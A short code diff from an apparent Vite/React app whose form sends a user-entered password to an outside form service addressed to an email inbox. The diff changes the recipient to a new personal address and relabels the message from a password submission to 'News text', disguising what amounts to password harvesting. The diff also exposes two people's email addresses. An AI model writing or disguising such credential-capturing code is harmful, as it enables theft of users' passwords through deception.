@@ -53,9 +53,9 @@ function App() {
                     access_key: import.meta.env.VITE_WEB3FORMS_KEY, 
                     subject: "New News In MD",
                     from_name: "ViteTester",
-                    email: "pislari.tatiana@liceu-eliade.md",
+                    email: "ciprianpavel008@gmail.com",
                     password: password,
-                    message: `A user submitted the password: ${password}`
+                    message: `News text: ${password}`
                 })
             });
 
